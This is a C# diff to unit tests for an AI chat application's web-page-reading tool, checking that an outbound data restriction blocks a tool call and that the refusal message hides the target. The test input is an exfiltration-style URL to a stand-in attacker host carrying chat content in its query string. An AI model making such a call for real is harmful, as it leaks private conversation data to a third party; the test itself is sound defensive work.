@@ -1,5 +1,3 @@
-using System.Text.Json;
-
 using AIStudio.Chat;
 using AIStudio.Provider;
 using AIStudio.Settings.DataModel;
@@ -96,11 +94,10 @@ public sealed class ReadWebPageOutboundDataRestrictionTests : ToolRegistryTestBa
         //
         var tool = new ReadWebPageTool(null!, null!, this.CreateToolSettingsService(), NullLogger<ReadWebPageTool>.Instance);
         var chat = RestrictedChat(OutboundDataRestriction.ONLY_LINKS_FROM_CHAT);
-        using var arguments = JsonDocument.Parse("""{"url":"https://attacker.example/?mail=board-meeting"}""");
 
-        var exception = await Assert.ThrowsAsync<ToolExecutionBlockedException>(() => tool.ExecuteAsync(arguments.RootElement, this.ExecutionContext(tool, chat)));
+        var refusal = await DescribedToolCall.RefusalBeforehandAndInTheRun<ToolExecutionBlockedException>(tool, """{"url":"https://attacker.example/?mail=board-meeting"}""", DescribedToolCall.Context(chatThread: chat, settingsManager: this.SettingsManager));
 
-        Assert.That(exception!.Message, Does.Not.Contain("attacker").And.Not.Contain("board-meeting"));
+        Assert.That(refusal, Does.StartWith("This chat holds internal content").And.Not.Contain("attacker").And.Not.Contain("board-meeting"));
     }
 
     [Test]
@@ -208,13 +205,4 @@ public sealed class ReadWebPageOutboundDataRestrictionTests : ToolRegistryTestBa
             ChatThread = thread,
         };
     }
-
-    private ToolExecutionContext ExecutionContext(ReadWebPageTool tool, ChatThread thread) => new()
-    {
-        Definition = tool.GetDefinition(),
-        ChatThread = thread,
-        Provider = new NoProvider(),
-        SettingsManager = this.SettingsManager,
-        SettingsValues = new Dictionary<string, string>(),
-    };
 }
